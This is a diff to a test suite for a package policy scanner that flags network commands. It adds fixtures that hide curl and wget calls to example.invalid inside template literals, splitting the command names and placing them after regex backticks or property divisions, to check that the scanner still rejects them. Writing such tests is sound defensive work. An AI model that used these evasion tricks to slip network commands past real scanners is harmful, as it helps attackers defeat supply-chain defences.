@@ -89,6 +89,8 @@ const controlHeaderAcceptFixtures = [
 
 const exportDefaultRegexRejectFixture = "export default /stray`/;\nexecSync(`cu${\"rl\"} --fail https://example.invalid`);\n";
 const exportDefaultRegexAcceptFixture = "export default /`curl --version`/;\n";
+const classExtendsRegexRejectFixture = "const execSync = value => value;\nRegExp.prototype.Base = class {};\nclass Value extends /stray`/.Base {}\nexecSync(`cu${\"rl\"} --fail https://example.invalid`);\n";
+const classExtendsRegexAcceptFixture = "RegExp.prototype.Base = class {};\nclass Value extends /`curl --version`/.Base {}\nnew Value();\n";
 
 for (const [label, source] of [...controlHeaderRejectFixtures, ...controlHeaderAcceptFixtures]) {
   test(`Node 24 parses ${label}`, () => {
@@ -107,8 +109,29 @@ for (const [label, source] of [
   });
 }
 
+for (const [label, source] of [
+  ['class extends regex before fixed template', classExtendsRegexRejectFixture],
+  ['class extends regex pseudo template', classExtendsRegexAcceptFixture],
+]) {
+  test(`Node 24 executes ${label}`, () => {
+    const result = spawnSync(process.execPath, ['--input-type=module', '-'], { input: source, encoding: 'utf8' });
+    assert.equal(result.status, 0, result.stderr || result.stdout);
+  });
+}
+
 test('runtime policy rejects fixed template after export default regex backtick', () => {
   const fx = fixture({ 'package.json': '{}\n', 'lib/bad.mjs': exportDefaultRegexRejectFixture });
+  try {
+    const result = run(fx.tarball);
+    assert.notEqual(result.status, 0, result.stdout);
+    const parsed = JSON.parse(result.stdout);
+    assert.equal(parsed.ok, false);
+    assert.equal(parsed.violations.some(item => item.rule === 'network-command'), true);
+  } finally { rmSync(fx.temporary, { recursive: true, force: true }); }
+});
+
+test('runtime policy rejects fixed template after class extends regex backtick', () => {
+  const fx = fixture({ 'package.json': '{}\n', 'lib/bad.mjs': classExtendsRegexRejectFixture });
   try {
     const result = run(fx.tarball);
     assert.notEqual(result.status, 0, result.stdout);
@@ -506,6 +529,8 @@ for (const [label, source] of [
   ['control-keyword optional-property call division before fixed template', "const result = api?.while(value) / `s${'sh'} -T git@example.invalid`;\n"],
   ['default property division before fixed template', "const result = api.default / `s${\"cp\"} file git@example.invalid:/tmp/file`;\n"],
   ['optional default property division before multiline fixed template', "const result = api?.default / `\nso${'cat'} TCP:example.invalid:443 STDIO`;\n"],
+  ['extends property division before fixed template', "const result = api.extends / `cu${\"rl\"} --fail https://example.invalid`;\n"],
+  ['optional extends property division before multiline fixed template', "const result = api?.extends / `\nwg${'et'} --quiet https://example.invalid`;\n"],
 ]) {
   test(`runtime policy rejects ${label}`, () => {
     const fx = fixture({ 'package.json': '{}\n', 'lib/bad.cjs': source });
@@ -538,6 +563,7 @@ for (const [label, path, source] of [
   ['JavaScript return-prefixed regex pseudo template', 'lib/value.mjs', "return /`curl --version`/;\n"],
   ...controlHeaderAcceptFixtures.map(([label, source]) => [label, 'lib/value.cjs', source]),
   ['JavaScript export default regex pseudo template', 'lib/value.mjs', exportDefaultRegexAcceptFixture],
+  ['JavaScript class extends regex pseudo template', 'lib/value.mjs', classExtendsRegexAcceptFixture],
   ['JavaScript unsupported nested template', 'lib/value.mjs', "const value = `cu${`rl`} --version`;\n"],
   ['JavaScript unsupported dynamic template containing fixed-looking text', 'lib/value.mjs', "const value = `cu${condition ? \"rl\" : suffix} --version`;\n"],
   ['shell straight-line longer command name', 'adapters/value.sh', '#!/bin/sh\nclient=cu\nclient="${client}rled"\n"$client" --version\n'],
